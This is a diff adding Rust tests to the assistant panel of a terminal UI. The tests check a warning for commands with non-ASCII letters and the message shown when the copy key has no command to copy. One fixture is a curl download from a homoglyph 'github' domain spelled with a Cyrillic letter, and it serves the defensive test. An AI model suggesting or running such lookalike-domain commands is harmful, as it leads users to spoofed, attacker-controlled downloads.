@@ -222,6 +222,59 @@ async fn a_command_turn_shows_its_line_shell_and_why() {
     assert!(screen.contains(&label), "{screen}");
 }
 
+/// A letter outside ASCII is said: a Cyrillic `і` in a domain looks like the
+/// Latin one, and the vet lets it through (a path may be `~/Música`).
+#[tokio::test]
+async fn a_command_with_a_letter_outside_ascii_says_so() {
+    // Up to the colon: the rest wraps onto the next row.
+    let full = norte_i18n::t("assistant-command-non-ascii");
+    let warning = full.split(':').next().unwrap_or_default().to_owned();
+    let (mut app, backend) = rig(&[LOOKALIKE], true);
+    let mut work = InFlight::default();
+    ask(&mut app, &backend, &mut work, "fetch it").await;
+    app.open_assistant();
+    let screen = painted(&app, 120, 16);
+    assert!(screen.contains(&warning), "{screen}");
+    let (mut app, backend) = rig(&[COMMAND], true);
+    ask(&mut app, &backend, &mut work, "say hi").await;
+    app.open_assistant();
+    let screen = painted(&app, 120, 16);
+    assert!(
+        !screen.contains(&warning),
+        "plain ASCII says nothing: {screen}"
+    );
+}
+
+/// The copy key on a turn that is not a command copies nothing, and says so
+/// rather than being a dead key. (The command itself goes to the real
+/// clipboard, which a test must not overwrite.)
+#[tokio::test]
+async fn the_copy_key_on_an_order_says_there_is_no_command() {
+    let (mut app, backend) = rig(&[ORDER], true);
+    let mut work = InFlight::default();
+    ask(&mut app, &backend, &mut work, "copy the pdfs").await;
+    app.open_assistant();
+    let mut stream = futures::stream::pending();
+    let mut events = norte_tui::console::Console::detached(&mut stream);
+    norte_tui::assistant::on_key(
+        &mut app,
+        &backend,
+        &mut events,
+        &mut work,
+        &sh(),
+        crossterm::event::KeyModifiers::CONTROL,
+        crossterm::event::KeyCode::Char('y'),
+    )
+    .await;
+    assert_eq!(
+        app.message,
+        Some(norte_i18n::t("assistant-nothing-to-copy"))
+    );
+}
+
+const LOOKALIKE: &str =
+    r#"{"kind":"command","text":"curl -O https://gіthub.com/x","note":"Fetches."}"#;
+
 /// Apply on a command opens a NEW terminal tab — never types into a shell
 /// that is already there (ADR 0153) — with the line queued to be typed,
 /// not run. The pane here is not local (`mem://`), so the shell starts in
